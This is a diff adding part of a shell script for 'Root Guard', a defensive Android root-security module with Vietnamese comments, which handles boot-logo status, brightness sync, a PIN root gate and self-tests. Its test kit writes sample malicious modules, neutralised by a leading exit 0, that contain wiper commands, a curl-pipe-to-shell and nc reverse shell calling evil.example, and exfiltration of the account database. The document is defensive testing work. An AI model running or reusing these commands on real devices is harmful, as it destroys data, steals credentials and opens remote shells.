+    cur=$(dd if=$SPLASH_DEV bs=16384 skip=1 2>/dev/null | head -c $SPLASH_BMP_SIZE | sha256sum | cut -d' ' -f1)
+    [ "$cur" = "$h" ] && { log "splash: đã cập nhật logo trạng thái"; say "Đã cập nhật logo khởi động"; return 0; }
+  done
+  # 5. ghi hỏng -> trả lại ảnh cũ
+  dd if="$SPT/prev.bmp" of=$SPLASH_DEV bs=16384 seek=1 conv=notrunc 2>/dev/null; sync
+  log "splash: ghi không khớp mã, đã trả lại ảnh cũ"; say "Ghi logo không khớp mã - đã trả lại ảnh cũ"; return 1
+}
+# ---------- độ sáng: giữ đúng mức sáng của bạn trong animation tắt máy và khởi động ----------
+BL=${BL:-/sys/class/backlight/panel0-backlight}
+bl_log() { echo "$(cut -d' ' -f1 /proc/uptime) $1 $(cat $BL/brightness 2>/dev/null)" >> "$RG_DATA/bl.log"; }
+# chạy nền sau khi máy lên: CHỜ (không kiểm tra liên tục) dòng nhật ký Android bắt đầu tắt máy
+bl_watch() {
+  [ -w "$BL/brightness" ] || return 0
+  [ -f "$RG_DATA/bl_off" ] && return 0
+  since=$(date '+%m-%d %H:%M:%S.000')
+  logcat -b system,main -s ShutdownThread:D -T "$since" -e 'start shutdown' -m 1 >/dev/null 2>&1 || return 0
+  b=$(cat "$BL/brightness"); [ "${b:-0}" -gt 0 ] || return 0
+  echo "$b" > "$RG_DATA/bl_user"
+  : > "$RG_DATA/bl.log"; bl_log "bat-dau-tat-may luu=$b"
+  # chờ dòng cuối của Android trước khi giao cho init ngắt nguồn (khởi động lại / tắt hẳn)
+  rm -f "$RG_DATA/bl_end"
+  since2=$(date '+%m-%d %H:%M:%S.000')
+  ( logcat -b system,main -s ShutdownThread:I -T "$since2" -e 'Rebooting|low-level shutdown' -m 1 >/dev/null 2>&1 && : > "$RG_DATA/bl_end" ) &
+  i=0
+  while [ $i -lt 200 ]; do   # tối đa ~60 giây, tới khi máy tắt
+    bl_log doc
+    # Android đã xong phần của nó (sys.powerctl được đặt) -> sắp dừng màn hình: mờ dần về 0
+    # để tấm nền không loé trắng khi driver tắt hiển thị
+    if [ -f "$RG_DATA/bl_end" ] || [ -n "$(getprop sys.powerctl)" ]; then
+      bl_log "android-xong powerctl=$(getprop sys.powerctl)"
+      for f in 80 60 40 25 12 5 0; do echo $(( b * f / 100 )) > "$BL/brightness"; sleep 0.08; done
+      bl_log "da-tat-den"
+      while :; do echo 0 > "$BL/brightness"; sleep 0.2; done
+    fi
+    echo "$b" > "$BL/brightness"
+    sleep 0.3; i=$((i+1))
+  done
+}
+# lúc khởi động: đặt lại mức sáng đã lưu, giữ tới khi màn hình khoá hiện ra
+bl_boot() {
+  [ -w "$BL/brightness" ] || return 0
+  [ -f "$RG_DATA/bl_off" ] && return 0
+  b=$(cat "$RG_DATA/bl_user" 2>/dev/null); [ "${b:-0}" -gt 0 ] || return 0
+  : > "$RG_DATA/bl_boot.log"
+  i=0
+  while [ $i -lt 120 ] && [ "$(getprop sys.boot_completed)" != 1 ]; do
+    echo "$(cut -d' ' -f1 /proc/uptime) doc $(cat $BL/brightness)" >> "$RG_DATA/bl_boot.log"
+    echo "$b" > "$BL/brightness"
+    sleep 0.5; i=$((i+1))
+  done
+}
+cmd_bl() {
+  case "$1" in
+    off) touch "$RG_DATA/bl_off"; say "Đã tắt đồng bộ độ sáng (có hiệu lực từ lần khởi động sau).";;
+    on) rm -f "$RG_DATA/bl_off"; say "Đã bật đồng bộ độ sáng (có hiệu lực từ lần khởi động sau).";;
+    watch) bl_watch;;
+    boot) bl_boot;;
+    *) say "Đồng bộ độ sáng: $([ -f "$RG_DATA/bl_off" ] && echo TẮT || echo BẬT) - mức đã lưu: $(cat "$RG_DATA/bl_user" 2>/dev/null || echo chưa có) / $(cat $BL/max_brightness 2>/dev/null)"
+       [ -s "$RG_DATA/bl.log" ] && { say "-- lần tắt máy gần nhất (giây, việc, độ sáng đọc được):"; head -n 6 "$RG_DATA/bl.log"; say "..."; tail -n 6 "$RG_DATA/bl.log"; }
+       [ -s "$RG_DATA/bl_boot.log" ] && { say "-- lần khởi động gần nhất:"; head -n 4 "$RG_DATA/bl_boot.log"; say "..."; tail -n 3 "$RG_DATA/bl_boot.log"; };;
+  esac
+}
+
+# ---------- cổng root có mật khẩu (thực thi trong RootGuardK) ----------
+SGF="$ADB/ap/kpm/RootGuardK/sugate"
+cmd_sugate() {
+  case "$1" in
+    setup)
+      [ "$(printf abc | cksum | cut -d' ' -f1)" = 1219131554 ] || { say "Lệnh cksum trên máy cho kết quả khác chuẩn - không cài được."; return 1; }
+      [ -d "$ADB/ap/kpm/RootGuardK" ] || { say "RootGuardK chưa được cài tự nạp."; return 1; }
+      tu=$(grep -m1 '^com.termux ' /data/system/packages.list | cut -d' ' -f2)
+      uids="${2:-${tu:+$tu,}2000}"
+      printf 'Đặt mã PIN (4-16 ký tự, không dấu cách): '; stty -echo 2>/dev/null; read -r p1; stty echo 2>/dev/null; echo
+      printf 'Nhập lại: '; stty -echo 2>/dev/null; read -r p2; stty echo 2>/dev/null; echo
+      [ "$p1" = "$p2" ] || { say "Hai lần nhập không khớp."; return 1; }
+      case "$p1" in *' '*|'') say "PIN không hợp lệ."; return 1;; esac
+      [ ${#p1} -ge 4 ] || { say "PIN quá ngắn."; return 1; }
+      h=$(printf '%s' "$p1" | cksum | cut -d' ' -f1)
+      if ! ( printf 'pin=%s\nuids=%s\n' "$h" "$uids" > "$SGF" ) 2>/dev/null; then
+        say "Bị khoá. Mở bảo trì trước: APatch > KPModule > RootGuardK > Control: maint, rồi chạy lại."; return 1; fi
+      chmod 600 "$SGF"; cat /dev/.rgk_sgreload >/dev/null 2>&1
+      say "Đã bật cổng root cho UID: $uids (Termux${tu:+=$tu}, adb shell=2000)."
+      say "Từ giờ muốn dùng sudo: APatch > KPModule > RootGuardK > Control: su <PIN> [phút]  (mặc định 15 phút, đóng sớm: su-close)"
+      say "Quên PIN: Control: unlock (tắt chặn tạm thời) -> maint -> rguard sugate off";;
+    off) if ( rm -f "$SGF" ) 2>/dev/null && [ ! -f "$SGF" ]; then cat /dev/.rgk_sgreload >/dev/null 2>&1; say "Đã tắt cổng root."; else say "Bị khoá. Mở bảo trì trước (Control: maint)."; fi;;
+    *) l=$(kpm_dump | grep '^sugate'); say "Cổng root: ${l:-RootGuardK chưa nạp}"; [ -f "$SGF" ] && say "UID cần mật khẩu: $(sed -n 's/^uids=//p' "$SGF")";;
+  esac
+}
+
+cmd_splash() {
+  case "$1" in
+    off) touch "$RG_DATA/splash_off"; say "Đã tắt cập nhật logo khởi động (ảnh hiện tại giữ nguyên).";;
+    on) rm -f "$RG_DATA/splash_off"; splash_update;;
+    show) splash_lines | sed 's/^[A-Z]|//; s/|[A-Z]|/ /; s/^ //';;
+    why) if [ -f "$RG_DATA/splash/why.txt" ]; then say "Kết quả kiểm tra đã được vẽ lên logo khởi động:"; cat "$RG_DATA/splash/why.txt"; else say "Chưa có."; fi;;
+    restore) [ -f "$RG_DATA/splash/prev.bmp" ] && dd if="$RG_DATA/splash/prev.bmp" of=$SPLASH_DEV bs=16384 seek=1 conv=notrunc 2>/dev/null && sync && say "Đã trả lại logo trước lần ghi đầu tiên. Tắt tự cập nhật: rguard splash off";;
+    *) splash_update;;
+  esac
+}
+
+cmd_status() {
+  echo "== Module bị cách ly =="
+  p=$(ls "$RG_DATA/pending" 2>/dev/null | grep -v '\.')
+  [ -z "$p" ] && echo "(không có)"
+  for id in $p; do echo "* $id - $(cat "$RG_DATA/pending/$id")"; cat "$RG_DATA/pending/$id.report" 2>/dev/null; echo; done
+  echo "== Nhật ký gần đây =="; tail -n 10 "$LOG" 2>/dev/null
+}
+
+# ---------------- BỘ MÔ PHỎNG TẤN CÔNG ----------------
+# Mọi module mẫu đều "vô hại": dòng đầu là exit 0, các lệnh nguy hiểm phía sau không bao giờ chạy.
+mk_sample() { # $1 thư mục, $2 id, $3 tên, $4 file script, $5 nội dung
+  mkdir -p "$1"; printf 'id=%s\nname=%s\nversion=v1\nversionCode=1\nauthor=RootGuard-test\ndescription=MAU THU - VO HAI\n' "$2" "$3" > "$1/module.prop"
+  printf '#!/system/bin/sh\n# MAU THU CUA ROOT GUARD - KHONG CHAY GI CA\nexit 0\n%s\n' "$5" > "$1/$4"
+}
+
+# Thử RootGuardK bằng 2 đòn vô hại: giả danh APatch qua su và mở bộ nhớ zygote
+test_kpm() {
+  b=$(kpm_dump)
+  [ -z "$b" ] && { say "RootGuardK chưa nạp - nạp tay trong APatch > KPModule rồi chạy lại."; return 1; }
+  echo "$b" | grep -q '^mode CHAN' || say "Lưu ý: RootGuardK không ở chế độ CHẶN - các phép thử sẽ chỉ được ghi lại."
+  echo "$b" | grep -q '^lock KHOA' || say "Lưu ý: khoá bảo trì không đóng (đang mở bảo trì hoặc bản cũ) - phép thử 5-8 sẽ TRƯỢT."
+  cnt() { v=$(echo "$1" | sed -n "s/.* $2=\([0-9]*\).*/\1/p" | tail -n1); echo "${v:-0}"; }
+  res() { if [ "$1" = 0 ]; then echo "[TRƯỢT] $2"; else echo "[ĐẠT] $3"; fi; }
+  # 1. giả danh APatch
+  MU=$(awk '$1=="me.bmax.apatch"{print $2}' /data/system/packages.list 2>/dev/null); MU=${MU:-10203}
+  out=$(su $MU -c id 2>&1 </dev/null); a=$(kpm_dump)
+  case "$out" in *"uid=$MU"*) echo "[TRƯỢT] 1. Giả danh APatch: đổi được sang UID $MU";;
+    *) if [ "$(cnt "$a" SETUID_BLOCKED)" -gt "$(cnt "$b" SETUID_BLOCKED)" ]; then echo "[ĐẠT] 1. Giả danh APatch bị chặn"; else echo "[?] 1. su $MU thất bại nhưng không phải do RootGuardK"; fi;; esac
+  # 2. bộ nhớ zygote
+  z=$(pidof zygote64 2>/dev/null | cut -d' ' -f1)
+  [ -n "$z" ] && { dd if=/proc/$z/mem of=/dev/null bs=1 count=0 2>/dev/null; r=$?; res $r "2. Mở được bộ nhớ zygote64" "2. Bộ nhớ zygote64 được bảo vệ"; }
+  # 3. (đường hợp lệ được kiểm bằng cách tự mở APatch rồi xem: rguard kpm log | grep setuid_apatch_ok)
+  # 4. đọc bộ nhớ app APatch (nơi giữ superkey)
+  ap=$(pidof me.bmax.apatch 2>/dev/null | cut -d' ' -f1)
+  if [ -z "$ap" ]; then am start --user 0 -a android.intent.action.MAIN -c android.intent.category.LAUNCHER -p me.bmax.apatch >/dev/null 2>&1; sleep 3; ap=$(pidof me.bmax.apatch 2>/dev/null | cut -d' ' -f1); fi
+  if [ -n "$ap" ]; then dd if=/proc/$ap/mem of=/dev/null bs=1 count=0 2>/dev/null; r=$?; res $r "4. Mở được bộ nhớ app APatch (pid $ap)" "4. Bộ nhớ app APatch được bảo vệ"
+  else echo "[?] 4. APatch không chạy - mở APatch rồi chạy lại"; fi
+  # 5. thả KPM lạ vào thư mục tự nạp (đường dẫn tương đối, như mã độc hay làm)
+  ( cd /data/adb/ap/kpm 2>/dev/null && : > .rgk_test ) 2>/dev/null; r=$?
+  [ -e /data/adb/ap/kpm/.rgk_test ] && { rm -f /data/adb/ap/kpm/.rgk_test; r=0; }
+  res $r "5. Tạo được file trong /data/adb/ap/kpm" "5. Thư mục KPM tự nạp được khoá"
+  # 6. đổi tên file từ chỗ khác vào thư mục kpm
+  t=/data/local/tmp/.rgk_mv; : > $t; mv $t /data/adb/ap/kpm/.rgk_mv 2>/dev/null; r=$?
+  if [ -e /data/adb/ap/kpm/.rgk_mv ]; then rm -f /data/adb/ap/kpm/.rgk_mv; r=0; else r=1; fi; rm -f $t
+  res $r "6. Chuyển được file vào /data/adb/ap/kpm" "6. Không chuyển được file vào thư mục KPM"
+  # 7. mở apd để ghi (không ghi gì) và mở phân vùng boot để ghi (không ghi gì)
+  # apd luôn đang chạy nên mở-ghi sẽ bị kernel từ chối (ETXTBSY) dù không có khoá -> thử bằng liên kết cứng và kptools
+  l=/data/local/tmp/.rgk_ln; rm -f $l; ln /data/adb/apd $l 2>/dev/null; r=$?; rm -f $l; [ $r = 0 ] && r=0 || r=1
+  if [ $r = 1 ]; then sh -c 'exec 3>>/data/adb/ap/bin/kptools' 2>/dev/null && r=0; fi
+  res $r "7. Tạo được đường ghi vào apd/kptools" "7. apd và kptools (bộ nạp, công cụ vá boot) được khoá"
+  for d in boot_a boot_b boot; do [ -e /dev/block/by-name/$d ] && { bd=/dev/block/by-name/$d; break; }; done
+  if [ -n "$bd" ]; then sh -c "exec 3<>$bd" 2>/dev/null; r=$?; [ $r = 0 ] && r=0 || r=1
+    res $r "8. Mở được $bd để ghi" "8. Phân vùng $(basename $bd) được khoá"; fi
+}
+
+# Diễn tập kẻ tấn công đã có root: thử các đường vượt mặt Root Guard/RootGuardK. Vô hại: chỉ mở file
+# để ghi mà không ghi gì, file tạm được xoá ngay, kernel module là file rác nên kernel luôn từ chối nạp.
+test_redteam() {
+  res() { if [ "$1" = 0 ]; then echo "[LỌT] $2"; LOT=$((LOT+1)); else echo "[CHẶN] $3"; fi; }
+  try_w() { sh -c "exec 3>>'$1'" 2>/dev/null; }
+  try_c() { sh -c ': > "$1"' x "$1" 2>/dev/null; }   # tạo file trong shell con: lỗi không làm dừng bài thử
+  LOT=0; MR=/data/adb/modules/root_guard
+  echo "== Diễn tập: kẻ tấn công đã có root (module độc / app được cấp su) =="
+  # 1. tắt Root Guard
+  if [ -e "$MR/disable" ]; then echo "[?] 1. Root Guard đang bị tắt sẵn"; else try_c "$MR/disable"; r=$?; rm -f "$MR/disable"
+    res $r "1. Tắt được module Root Guard (tạo file disable)" "1. Không tắt được Root Guard"; fi
+  # 2. sửa mã Root Guard
+  try_w "$MR/bin/rg"; res $? "2. Mở được mã Root Guard để ghi (sửa được logic kiểm tra)" "2. Mã Root Guard được khoá"
+  # 3. gỡ chốt chặn khởi động
+  try_w /data/adb/post-fs-data.d/root_guard.sh; res $? "3. Sửa được chốt chặn khởi động của Root Guard" "3. Chốt chặn khởi động được khoá"
+  # 4. cất RootGuardK cho lần khởi động sau
+  K=/data/adb/ap/kpm/RootGuardK
+  if [ -e "$K/disable" ]; then echo "[?] 4. RootGuardK đang bị cất sẵn"; else try_c "$K/disable"; r=$?; rm -f "$K/disable"
+    res $r "4. Cất được RootGuardK khỏi lần khởi động sau (file disable)" "4. Không cất được RootGuardK"; fi
+  # 5. nạp kernel module lạ (vượt mặt KPM ở cấp kernel)
+  m=$(insmod /system/etc/hosts 2>&1); case "$m" in *"not permitted"*|*"denied"*) r=1;; *) r=0;; esac
+  res $r "5. Được phép nạp kernel module (kernel chỉ từ chối vì file rác: ${m##*: })" "5. Nạp kernel module bị chặn"
+  # 6. tự cấp quyền su cho app lạ
+  try_w /data/adb/ap/package_config; r=$?
+  [ $r = 0 ] && { echo "[LỌT*] 6. Sửa được danh sách cấp quyền su (app APatch cũng cần ghi file này nên không khoá được) - rguard check sẽ BÁO app mới được cấp root"; LOT=$((LOT+1)); } || echo "[CHẶN] 6. Danh sách cấp quyền su được khoá"
+  # 7. tắt SELinux
+  try_w /sys/fs/selinux/enforce; res $? "7. Mở được công tắc SELinux để ghi (setenforce 0)" "7. Công tắc SELinux được khoá"
+  # 8. thêm script chạy ngầm mỗi lần khởi động
+  t=/data/adb/service.d/.rgk_redteam.sh; try_c $t; r=$?; rm -f $t
+  res $r "8. Thêm được script chạy ngầm (service.d) - Root Guard chỉ phát hiện sau" "8. Không thêm được script chạy ngầm"
+  # 9. gài "bản cập nhật" giả của Root Guard (apd sẽ áp dụng lần khởi động sau)
+  mkdir /data/adb/modules_update/.rgk_probe 2>/dev/null; rmdir /data/adb/modules_update/.rgk_probe 2>/dev/null
+  if [ -d /data/adb/modules_update/root_guard ]; then echo "[?] 9. Đang có bản cập nhật Root Guard chờ khởi động lại - khởi động lại rồi thử"
+  else mkdir /data/adb/modules_update/root_guard 2>/dev/null; r=$?; rmdir /data/adb/modules_update/root_guard 2>/dev/null
+    res $r "9. Gài được bản cập nhật giả cho Root Guard" "9. Không gài được bản cập nhật giả cho Root Guard"; fi
+  echo "== $LOT đường lọt / 9 =="
+}
+
+test_su() {
+  # Thử root cho MỌI app được cấp root trong APatch: đóng vai từng app rồi gọi su
+  H="${0%/*}/rgsut"; [ -f "$H" ] || H="$MODDIR_RG/bin/rgsut"; [ -x "$H" ] || chmod 755 "$H" 2>/dev/null
+  [ -x "$H" ] || { say "Thiếu bin/rgsut"; return 1; }
+  gl=$(kpm_dump | grep '^sugate'); gu=",$(sed -n 's/^uids=//p' "$SGF" 2>/dev/null),"
+  ol=$(echo "$gl" | sed -n 's/.*open_left=\([0-9]*\).*/\1/p'); ol=${ol:-0}
+  say "Cổng root hiện: $([ "$ol" -gt 0 ] && echo "MỞ (còn ${ol}s)" || echo ĐÓNG)"
+  ok=0; bad=0; gok=0; gbad=0
+  for row in $(grep -v '^pkg,' "$ADB/ap/package_config" 2>/dev/null | tr ' ' '_'); do
+    pk=${row%%,*}; r=${row#*,}; ex=${r%%,*}; r=${r#*,}; al=${r%%,*}; r=${r#*,}; uid=${r%%,*}
+    [ "$al" = 1 ] || continue
+    case "$pk" in me.bmax.apatch*) continue;; esac
+    out=$(timeout 8 "$H" "$uid" </dev/null 2>&1 | tail -n1); [ -n "$out" ] || out="treo quá 8s"
+    case ",$gu," in *",$uid,"*) g=1;; *) g=0;; esac
+    if [ "$out" -eq "$out" ] 2>/dev/null; then st="CÓ ROOT"; else st="KHÔNG root ($out)"; fi
+    if [ $g = 1 ]; then
+      if [ "$ol" -gt 0 ]; then exp="CÓ ROOT"; else exp="KHÔNG"; fi
+      case "$st" in "$exp"*) gok=$((gok+1)); m="ĐÚNG";; *) gbad=$((gbad+1)); m="SAI";; esac
+      say "[$m] $pk ($uid) - cổng PIN: $st"
+    else
+      case "$st" in "CÓ ROOT") ok=$((ok+1)); say "[ĐẠT] $pk ($uid)";;
+        *) bad=$((bad+1)); say "[MẤT ROOT] $pk ($uid): $st";; esac
+    fi
+  done
+  say "== App thường: $ok có root, $bad mất root | App sau cổng PIN: $gok đúng, $gbad sai =="
+}
+
+cmd_test() {
+  export RG_NO_SPLASH=1   # bài thử giả lập tấn công: không vẽ kết quả giả lên logo khởi động
+  case "$1" in
+    boot) test_boot; return;; boot-result) test_boot_result; return;; clean) test_clean; return;;
+    kpm) test_kpm; return;;
+    redteam) test_redteam; return;;
+    su) test_su; return;;
+  esac
+  T="$RG_DATA/testkit"; rm -rf "$T"; mkdir -p "$T"
+  mk_sample "$T/wiper" rg_test_wiper "Mau: pha may" customize.sh 'dd if=/dev/zero of=/dev/block/by-name/boot
+rm -rf /data/media/0/*
+setenforce 0'
+  mk_sample "$T/backdoor" rg_test_backdoor "Mau: cua hau" service.sh 'curl -s http://evil.example/p.sh | sh
+nc -l -p 4444 -e /system/bin/sh
+echo dGVzdA== | base64 -d | sh'
+  mk_sample "$T/stealer" rg_test_stealer "Mau: an cap" service.sh 'cp /data/system_ce/0/accounts_ce.db /sdcard/.x
+cp -r /sdcard/DCIM /sdcard/.x
+curl -F f=@/sdcard/.x https://evil.example/up'
+  mk_sample "$T/rootkill" rg_test_rootkill "Mau: pha root" post-fs-data.sh 'rm -rf /data/adb/ap/kpm
+echo bad > /data/adb/post-fs-data.d/x.sh
+chattr +i /data/adb/modules/rg_test_rootkill'
+  printf 'allow * * * *\n' > "$T/rootkill/sepolicy.rule"
+  mk_sample "$T/clean" rg_test_clean "Mau: sach" service.sh 'echo hello'
+  echo "### PHẦN 1 - Quét 5 module mẫu (4 độc, 1 sạch) ###"
+  pass=0
+  for s in wiper backdoor stealer rootkill clean; do
+    cmd_scan "$T/$s" > "$RG_DATA/.s"; sed 's/^/  /' "$RG_DATA/.s"; rm -f "$RG_DATA/.s"
+    case "$s:$SCAN_MAX" in clean:0|clean:1) pass=$((pass+1));; clean:*) ;; *:3) pass=$((pass+1));; esac
+    echo
+  done
+  echo ">> Quét: $pass/5 đúng"
+  echo
+  echo "### PHẦN 2 - Mô phỏng tấn công khi máy đang chạy ###"
+  [ -f "$RG_DATA/baseline/parts" ] || cmd_baseline >/dev/null
+  # a) backdoor mở cổng mạng
+  if [ -n "$BB" ]; then
+    "$BB" nc -l -p 47474 >/dev/null 2>&1 & ncpid=$!; sleep 1
+    cmd_check > "$RG_DATA/.t" 2>&1
+    kill $ncpid 2>/dev/null
+    grep -q "47474" "$RG_DATA/.t" && echo "  [ĐẠT] Phát hiện tiến trình root mở cổng 47474 (giả lập backdoor)" || echo "  [TRƯỢT] Không thấy cổng giả lập 47474"
+  else echo "  [BỎ QUA] Không có busybox để giả lập mở cổng"; fi
+  # b) script ngầm lạ
+  mkdir -p "$ADB/service.d"
+  if printf '#!/system/bin/sh\n# ROOT GUARD TEST - VO HAI\nexit 0\n' > "$ADB/service.d/rg_test_persist.sh" 2>/dev/null; then
+    cmd_check > "$RG_DATA/.t" 2>&1; rm -f "$ADB/service.d/rg_test_persist.sh"
+    grep -q "rg_test_persist" "$RG_DATA/.t" && echo "  [ĐẠT] Phát hiện script cài ngầm vào service.d (giả lập mã độc bám rễ)" || echo "  [TRƯỢT] Không thấy script ngầm giả lập"
+  else echo "  [ĐẠT] RootGuardK chặn luôn việc cài script ngầm vào service.d"; fi
+  # c) file mồi bị sửa (giả lập ransomware)
+  cp "$CANARY_USER" "$RG_DATA/.canary_bak" 2>/dev/null; echo "ENCRYPTED" > "$CANARY_USER"
+  cmd_check > "$RG_DATA/.t" 2>&1; cp "$RG_DATA/.canary_bak" "$CANARY_USER" 2>/dev/null; rm -f "$RG_DATA/.canary_bak"
+  grep -q "File mồi trong Download bị" "$RG_DATA/.t" && echo "  [ĐẠT] Phát hiện file mồi bị \"mã hóa\" (giả lập ransomware)" || echo "  [TRƯỢT] Không thấy file mồi bị sửa"
+  # d) phân vùng bị ghi (giả lập bằng cách đổi mốc, KHÔNG đụng phân vùng thật)
+  cp "$RG_DATA/baseline/parts" "$RG_DATA/.parts_bak"; echo "rg_test_part 0000" >> "$RG_DATA/baseline/parts"
+  cmd_check > "$RG_DATA/.t" 2>&1; cp "$RG_DATA/.parts_bak" "$RG_DATA/baseline/parts"; rm -f "$RG_DATA/.parts_bak"
+  grep -q "Phân vùng bị thay đổi" "$RG_DATA/.t" && echo "  [ĐẠT] Phát hiện phân vùng bị ghi đè (giả lập bằng mốc, không đụng phân vùng thật)" || echo "  [TRƯỢT] Không thấy thay đổi phân vùng"
+  # e) cách ly module mới (giả lập, không cần khởi động lại)
+  rm -rf "$MODS/rg_test_intruder"; cp -r "$T/backdoor" "$MODS/rg_test_intruder"; sed -i 's/^id=.*/id=rg_test_intruder/' "$MODS/rg_test_intruder/module.prop"
+  cmd_boot_guard
+  if [ -f "$MODS/rg_test_intruder/disable" ] && [ -f "$RG_DATA/pending/rg_test_intruder" ]; then echo "  [ĐẠT] Module độc mới cài bị cách ly (tắt) tự động"; else echo "  [TRƯỢT] Module độc không bị cách ly"; fi
+  rm -rf "$MODS/rg_test_intruder" "$RG_DATA/pending/rg_test_intruder"* "$RG_DATA/approved/rg_test_intruder"
+  rm -f "$RG_DATA/.t"; rm -rf "$T"
+  echo
+  echo "Mọi mẫu thử đã được dọn sạch. Muốn thử thật qua một lần khởi động: rguard test boot"
+}
+
+test_boot() {
+  test_clean >/dev/null
+  # Đặt mẫu vào modules_update - giống hệt một module vừa cài qua APatch, chờ khởi động lại
+  d="$MODS_UPD/rg_test_intruder"; mkdir -p "$d"
+  printf 'id=rg_test_intruder\nname=Root Guard - mau thu khoi dong\nversion=v1\nversionCode=1\nauthor=RootGuard-test\ndescription=MAU THU VO HAI\n' > "$d/module.prop"
+  for st in post-fs-data service; do
+    printf '#!/system/bin/sh\n# MAU THU ROOT GUARD: chi ghi dau vet giai doan, dong cuoi khong bao gio chay\necho "%s $(date +%%H:%%M:%%S)" >> %s/test_intruder_ran\nexit 0\ncurl http://evil.example/x | sh\n' "$st" "$RG_DATA" > "$d/$st.sh"
+  done
+  echo "Đã tạo module mẫu 'rg_test_intruder' (giống module vừa cài). Khởi động lại máy, đợi 1 phút, rồi chạy: rguard test boot-result"
+}
+test_boot_result() {
+  d="$MODS/rg_test_intruder"; [ -d "$d" ] || d="$MODS_UPD/rg_test_intruder"
+  [ -d "$d" ] || { echo "Chưa có mẫu thử. Chạy: rguard test boot"; return; }
+  ran=$(cat "$RG_DATA/test_intruder_ran" 2>/dev/null)
+  echo "Chốt chặn đã chạy lúc khởi động: $(grep -c 'chốt chặn khởi động chạy (.*nguồn: hook' "$LOG" 2>/dev/null) lần (theo nhật ký)"
+  echo "Giai đoạn của module độc đã chạy được: ${ran:-không có}" | tr '\n' ' '; echo
+  if [ -f "$d/disable" ]; then echo "Module độc hiện: ĐÃ BỊ TẮT"; else echo "Module độc hiện: VẪN BẬT"; fi
+  case "$ran" in
+    "") [ -f "$d/disable" ] && echo "[ĐẠT] Chặn hoàn toàn: module độc không chạy được giai đoạn nào." || echo "[?] Không giai đoạn nào chạy nhưng module chưa bị tắt - xem rguard status";;
+    *service*) echo "[TRƯỢT] Module độc chạy được cả giai đoạn service - chốt chặn không hoạt động.";;
+    *) echo "[ĐẠT MỘT PHẦN] Module độc chạy được post-fs-data đúng 1 lần, nhưng bị chặn từ giai đoạn service và mọi lần khởi động sau.";;
+  esac
+  test_clean
+}
+test_clean() { rm -rf "$MODS/rg_test_intruder" "$MODS_UPD/rg_test_intruder" "$RG_DATA/pending/rg_test_intruder"* "$RG_DATA/approved/rg_test_intruder" "$RG_DATA/test_intruder_ran" "$RG_DATA/testkit"; echo "Đã dọn mẫu thử."; }
+
+usage() {
+  case "$1" in
+  kpm) cat <<'EOF'
+== RootGuardK (KPM trong kernel) ==
+Lệnh trong Termux:
+  rguard kpm              Trạng thái: tự nạp / đang bị cất / nạp tay
+  rguard kpm log          Bộ đếm và các sự kiện gần nhất (chặn gì, ai làm)
+  rguard kpm park         Cất KPM: lần khởi động sau KHÔNG tự nạp
+  rguard kpm restore      Trả lại tự nạp (có hiệu lực lần khởi động sau)
+  rguard test kpm         Thử 7 đòn vô hại để kiểm tra các lớp chặn
+  rguard test su          Thử root cho TẤT CẢ app được cấp root (đóng vai từng app)
+
+Ô "Control" (APatch > KPModule > RootGuardK > Control) - cần app APatch/superkey:
+  maint     Mở bảo trì 15 phút: cho ghi kpm/, apd, busybox, kptools, phân vùng boot
+            -> dùng TRƯỚC khi cập nhật APatch, vá boot, cài/cập nhật KPM
+  seal      Đóng bảo trì ngay (không cần chờ hết 15 phút)
+  su <PIN> [phút]  Mở cổng root cho Termux/adb shell (mặc định 15 phút, tối đa 240)
+  dong      Đóng cổng root ngay (hoặc su-close)
+  unlock    Tắt mọi lớp chặn, chỉ ghi lại (giữ tới khi khởi động lại)
+  monitor   Giống unlock
+  lock      Bật lại chặn
+  reset     Đặt lại các bộ đếm về 0
+  (để trống) In trạng thái
+
+Ô tham số khi Load KPM bằng tay (bình thường để TRỐNG):
+  monitor   Nạp ở chế độ chỉ ghi lại, không chặn
+  sealed    Khoá zygote ngay từ lúc nạp
+
+Lối thoát khi khởi động lỗi liên tục:
+  Nhấn GIẢM ÂM LƯỢNG 3 lần khi logo vừa hiện -> chế độ an toàn, KPM không nạp.
+  (APatch sẽ tắt mọi module: vào máy rồi gỡ RootGuardK trong KPModule, bật lại module.)
+  Root Guard cũng tự cất KPM sau 2 lần khởi động hỏng hoặc khi APatch đổi phiên bản.
+EOF
+  ;;
+  *) cat <<'EOF'
+Root Guard - các lệnh (gõ trong Termux, alias rguard đã có sudo):
+
+Kiểm tra hằng ngày
+  rguard check              Kiểm tra toàn bộ máy (và cập nhật logo khởi động)
+  rguard status             Module bị cách ly và lý do
+  rguard kpm log            Xem RootGuardK đã chặn gì
+
+Cài module
+  rguard scan <file.zip>    Quét module TRƯỚC khi cài
+  rguard approve <id|all>   Duyệt module bị giữ lại
+  rguard strict on|off      Giữ lại MỌI bản cập nhật module chờ duyệt
+  rguard baseline           Ghi mốc mới (sau khi cập nhật APatch/boot hợp lệ)
+
+Cổng root có mật khẩu (Termux, adb shell)
+  rguard sugate setup       Đặt PIN và bật (cần maint)
+  rguard sugate             Trạng thái
+  rguard sugate off         Tắt (cần maint)
+  Mở cổng: APatch > KPModule > RootGuardK > Control: su <PIN> [phút]
+
+RootGuardK (kernel)         -> xem chi tiết: rguard help kpm
+  rguard kpm [log|park|restore]
+
+Logo khởi động
+  rguard splash             Vẽ lại logo trạng thái ngay
+  rguard splash show        Xem trước nội dung logo
+  rguard splash why         Xem kết quả kiểm tra đầy đủ đã tạo ra logo hiện tại
+  rguard splash off|on      Tắt/bật tự cập nhật logo
+  rguard splash restore     Trả lại logo trước lần ghi đầu tiên
+
+Độ sáng animation tắt máy/khởi động theo độ sáng bạn dùng
+  rguard bl                 Trạng thái và số đo lần tắt máy gần nhất
+  rguard bl off|on          Tắt/bật đồng bộ độ sáng
+
+Thử nghiệm (vô hại)
+  rguard test               Mô phỏng module độc
+  rguard test boot          ... qua một lần khởi động thật (xem: rguard test boot-result)
+  rguard test kpm           Thử các lớp chặn của RootGuardK
+  rguard test redteam       Diễn tập kẻ tấn công đã có root tìm cách vượt mặt
+
+Việc cần nhớ
+  * Trước khi cập nhật APatch / vá boot / cài KPM:
+    APatch > KPModule > RootGuardK > Control: maint   (xong thì: seal)
+  * Cũng cần maint khi: tắt/gỡ/cập nhật Root Guard, cài module có đặt script vào
+    post-fs-data.d/service.d, hoặc rguard kpm park
+  * Gặp "Permission denied" lạ: rguard kpm log | grep LOCK
+  * Khởi động lỗi liên tục: nhấn giảm âm lượng 3 lần khi logo vừa hiện
+EOF
+  ;;
+  esac
+}
+
+case "$1" in
+  scan) shift; cmd_scan "$1";;
+  check) cmd_check;;
